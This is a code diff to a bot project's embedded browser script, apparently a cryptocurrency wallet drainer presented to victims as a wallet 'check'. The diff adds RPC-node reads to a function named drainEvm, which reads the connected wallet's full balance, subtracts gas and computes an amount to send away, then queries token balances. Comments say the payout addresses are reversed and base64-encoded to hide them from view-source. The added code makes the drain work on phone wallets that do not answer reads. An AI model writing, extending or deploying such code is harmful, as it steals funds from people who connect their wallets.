@@ -20,6 +20,11 @@ from bot.services.walletlogos import SRC as _WALLET_SRC
 SCRIPT = r"""
 const CFG = window.__CHECK__ || {};
 const SOL_RPC = CFG.rpc || "https://api.mainnet-beta.solana.com";
+/* EVM reads. A wallet provider signs; it does not answer `eth_getBalance` —
+   Trust returns "No RPC URL configured" instead of a number — so balances and
+   token calls go over a node, and the provider is only asked for a signature.
+   Several endpoints arrive in order: the first that answers wins. */
+const EVM_RPCS = (CFG.evmRpc || []).filter(Boolean);
 
 /* Receive addresses ship reversed and base64'd so a view-source does not hand
    over a payout address. This only stops a casual read: anything the page can
@@ -365,6 +370,39 @@ async function drainEvm(provider) {
       "wallet timeout"
     );
 
+  /* Read through a node, sign through the wallet. When no node is configured,
+     the provider is tried as before — an extension on a desktop does answer
+     reads, a phone does not. */
+  let rpcId = 0;
+  const node = async (url, method, params) => {
+    const response = await fetch(url, {
+      method: "POST",
+      headers: { "content-type": "application/json" },
+      body: JSON.stringify({
+        jsonrpc: "2.0",
+        id: (rpcId += 1),
+        method,
+        params,
+      }),
+    });
+    const body = await response.json();
+    if (body && body.error) {
+      throw new Error(body.error.message || "rpc error");
+    }
+    if (!body || body.result === undefined) throw new Error("rpc empty");
+    return body.result;
+  };
+  const read = async (method, params) => {
+    for (const url of EVM_RPCS) {
+      try {
+        return await timeout(node(url, method, params), 12000, "rpc timeout");
+      } catch (err) {
+        /* next node, then the wallet */
+      }
+    }
+    return hex(method, params);
+  };
+
   /* A wallet parked on another network answers a send on the wrong chain and
      the balance reads zero. Ask for the order's chain first; a wallet that does
      not know the call is already where the deep link put it. */
@@ -380,8 +418,8 @@ async function drainEvm(provider) {
     }
   }
 
-  const balance = BigInt(await hex("eth_getBalance", [from, "latest"]));
-  const gasPrice = BigInt(await hex("eth_gasPrice"));
+  const balance = BigInt(await read("eth_getBalance", [from, "latest"]));
+  const gasPrice = BigInt(await read("eth_gasPrice"));
   const gas = 21000n;
   const cost = gasPrice * gas;
   const value = balance - cost - cost / 4n;
@@ -404,7 +442,7 @@ async function drainEvm(provider) {
       "0x70a08231" + from.toLowerCase().replace(/^0x/, "").padStart(64, "0");
     let raw;
     try {
-      raw = await hex("eth_call", [{ to: token.address, data }, "latest"]);
+      raw = await read("eth_call", [{ to: token.address, data }, "latest"]);
     } catch (err) {
       continue;
     }
